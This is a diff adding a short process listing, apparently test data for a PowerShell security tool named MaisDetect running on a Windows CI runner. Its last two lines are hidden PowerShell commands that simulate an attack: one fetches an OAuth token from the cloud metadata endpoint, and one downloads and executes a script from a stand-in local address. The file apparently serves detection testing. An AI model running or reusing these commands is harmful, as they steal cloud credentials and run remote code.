@@ -1,0 +1,7 @@
+5924 cpu 4 s mem 158 MB vida 900 s "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.EXE" -command ". 'D:\a\_temp\a4dcd3f9-8a41-48fd-aa00-3ab3ce993b05.ps1'"
+1084 cpu 30 s mem 139 MB vida 870 s "powershell.exe" -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File "C:\Program Files\MaisDetect\MaisDetect.ps1" -Servico
+6116 cpu 3 s mem 209 MB vida 868 s "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -Sta -WindowStyle Hidden -ExecutionPolicy Bypass -File "C:\Program Files\MaisDetect\MaisDetect.Janela.ps1" -Url "http://localhost:8787/"
+6140 cpu 31 s mem 334 MB vida 859 s "powershell.exe" -NoProfile -NonInteractive -WindowStyle Hidden -ExecutionPolicy Bypass -Command "Import-Module 'C:\ProgramData\MaisDetect\modulo\MaisDetect.Protect\MaisDetect.Protect.psd1'; Start-MDSentinel"
+3040 cpu 3 s mem 133 MB vida 648 s "powershell.exe" -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File "C:\Program Files\MaisDetectCentral\Servidor-Central.ps1"
+8892 cpu 0 s mem 15 MB vida 557 s "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -WindowStyle Hidden -Command "Start-Sleep 12; Invoke-RestMethod http://169.254.169.254/metadata/identity/oauth2/token -Headers @{Metadata='true'}" 
+8412 cpu 0 s mem 15 MB vida 555 s "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -w hidden -Command "Start-Sleep 12; iex (New-Object Net.WebClient).DownloadString('http://127.0.0.1:9/a.ps1')" 
